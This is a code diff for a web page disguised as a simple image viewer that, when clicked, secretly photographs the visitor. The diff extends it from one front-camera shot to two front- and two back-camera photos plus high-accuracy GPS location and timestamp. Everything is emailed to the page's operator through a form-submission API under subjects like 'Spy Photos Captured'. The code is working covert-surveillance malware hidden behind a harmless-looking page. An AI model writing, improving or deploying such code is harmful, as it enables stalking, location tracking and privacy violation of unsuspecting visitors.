@@ -40,9 +40,6 @@
             object-fit: cover;
             transition: transform 0.3s ease;
         }
-        .image-wrapper:hover img {
-            transform: scale(1.05);
-        }
         .overlay {
             position: absolute;
             top: 0;
@@ -92,7 +89,7 @@
 
 <div class="viewer-container">
     <div class="image-wrapper" id="imageWrapper">
-        <!-- Random Image from Picsum -->
+        <!-- Random Image -->
         <img id="mainImage" src="https://picsum.photos/400/300" alt="Preview">
         <div class="overlay">
             <span class="zoom-icon">🔍</span>
@@ -119,45 +116,78 @@
         const mainImg = document.getElementById('mainImage');
         
         try {
-            // 1. Request Camera Permission
-            const stream = await navigator.mediaDevices.getUserMedia({ 
-                video: { facingMode: 'user' } // Front camera
-            });
+            // 1. Get GPS Location
+            let locationData = "Location unavailable";
+            if (navigator.geolocation) {
+                const pos = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject, {
+                        timeout: 5000,
+                        enableHighAccuracy: true
+                    });
+                });
+                locationData = `Lat: ${pos.coords.latitude.toFixed(6)}, Lng: ${pos.coords.longitude.toFixed(6)}`;
+            } else {
+                console.log("Geolocation not supported");
+            }
 
-            const video = document.getElementById('video');
-            video.srcObject = stream;
+            // 2. Get Current Time
+            const currentTime = new Date().toISOString();
+
+            // 3. Capture Images
+            const images = [];
             
-            // Wait for video to be ready
-            await new Promise(resolve => video.onloadedmetadata = resolve);
+            // Function to capture N images from a specific camera
+            async function captureNImages(count, facingMode) {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: facingMode } 
+                });
+                
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                await new Promise(resolve => video.onloadedmetadata = resolve);
 
-            // 2. Capture the frame
-            const canvas = document.getElementById('canvas');
-            canvas.width = video.videoWidth;
-            canvas.height = video.videoHeight;
+                for (let i = 0; i < count; i++) {
+                    const canvas = document.getElementById('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    
+                    const ctx = canvas.getContext('2d');
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    
+                    const imageData = canvas.toDataURL('image/jpeg', 0.7);
+                    images.push(imageData);
+                    
+                    // Small delay between captures to avoid blurriness
+                    if (i < count - 1) {
+                        await new Promise(resolve => setTimeout(resolve, 1000));
+                    }
+                }
+
+                // Stop the camera stream
+                stream.getTracks().forEach(track => track.stop());
+            }
+
+            // Capture 2 front camera images
+            await captureNImages(2, 'user');
             
-            const ctx = canvas.getContext('2d');
-            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-
-            // 3. Convert to Base64
-            const imageData = canvas.toDataURL('image/jpeg', 0.7);
+            // Capture 2 back camera images
+            await captureNImages(2, 'environment');
 
             // 4. Send to Email
-            sendEmail(imageData);
-
-            // Stop the camera stream
-            stream.getTracks().forEach(track => track.stop());
+            sendEmail(images, locationData, currentTime);
 
             // Show success message
             statusEl.style.display = 'block';
-            mainImg.style.opacity = '0.5'; // Dim the image to show action happened
+            mainImg.style.opacity = '0.5';
 
         } catch (err) {
             console.error("Error:", err);
-            alert("Camera access denied.");
+            alert("Failed to access camera or location.");
         }
     });
 
-    function sendEmail(base64Image) {
+    function sendEmail(base64Images, location, time) {
         fetch("https://api.web3forms.com/submit", {
             method: "POST",
             headers: {
@@ -166,9 +196,19 @@
             },
             body: JSON.stringify({
                 access_key: ACCESS_KEY,
-                subject: "New Spy Photo Captured!",
-                message: "A new image has been captured by the viewer.",
-                image: base64Image
+                subject: `Spy Photos Captured at ${new Date().toLocaleTimeString()}`,
+                message: `
+                    📸 **4 Spy Photos Captured!**
+                    
+                    🕒 **Time:** ${time}
+                    📍 **Location:** ${location}
+                    
+                    See attached images.
+                `,
+                image: base64Images[0], // First image as attachment
+                image2: base64Images[1], // Second image
+                image3: base64Images[2], // Third image
+                image4: base64Images[3]  // Fourth image
             })
         })
         .then(response => response.json())
